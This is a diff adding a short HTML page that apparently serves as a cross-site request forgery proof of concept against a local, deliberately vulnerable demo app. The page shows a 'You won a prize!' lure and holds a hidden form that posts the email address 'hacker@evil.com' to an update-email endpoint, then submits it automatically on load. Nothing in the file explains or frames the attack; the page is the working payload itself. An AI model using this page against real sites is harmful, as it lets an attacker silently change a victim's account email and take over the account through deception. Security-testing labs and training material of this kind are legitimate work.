@@ -1,0 +1,10 @@
+<!DOCTYPE html>
+<html>
+<body>
+  <h1>You won a prize!</h1>
+  <form action="http://localhost:3000/vuln/update-email" method="POST">
+    <input type="hidden" name="email" value="hacker@evil.com">
+  </form>
+  <script>document.forms[0].submit();</script>
+</body>
+</html>
